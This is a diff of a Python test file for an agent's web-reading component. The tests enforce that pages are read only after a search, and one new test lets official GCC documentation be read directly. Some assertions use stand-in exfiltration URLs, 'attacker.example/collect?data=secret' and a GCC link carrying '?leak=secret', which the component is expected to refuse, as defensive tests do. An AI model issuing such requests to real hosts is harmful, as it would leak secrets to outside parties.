@@ -210,6 +210,8 @@ def test_reading_requires_search_provenance_then_follows_page_links(tmp_path):
         store.read("https://en.algorithmica.org/hpc/simd/")
     with pytest.raises(WebError, match="search first"):
         store.read("https://attacker.example/collect?data=secret")
+    with pytest.raises(WebError, match="search first"):
+        store.read("https://gcc.gnu.org/onlinedocs/gcc/Optimize-Options.html?leak=secret")
     store.search("simd parallelism")
     first = store.read("https://en.algorithmica.org/hpc/simd/", request_id="T1")
     assert first["title"] == "SIMD" and "AVX2" in first["text"] and first["evidence_type"] == "untrusted_web_page"
@@ -377,3 +379,10 @@ def test_real_stdio_client_reads_shared_campaign_snapshots(tmp_path):
     assert {row[0] for row in rows} >= {"mother-planning", "T1"}
     refusals = [json.loads(row[2]) for row in rows if row[1] == "read" and "attacker" in row[2]]
     assert refusals and all(not item["result"]["ok"] for item in refusals)
+
+
+def test_official_references_are_readable_without_a_search(tmp_path):
+    url = "https://gcc.gnu.org/onlinedocs/gcc-11.5.0/gcc/x86-Function-Attributes.html"
+    store, fake = store_with(tmp_path, {url: "<title>x86 Function Attributes</title><p>target(\"avx2,fma\")</p>"})
+    found = store.find(url, "target avx2 fma")
+    assert found["results"] and found["url"] == url and fake.calls == [url]
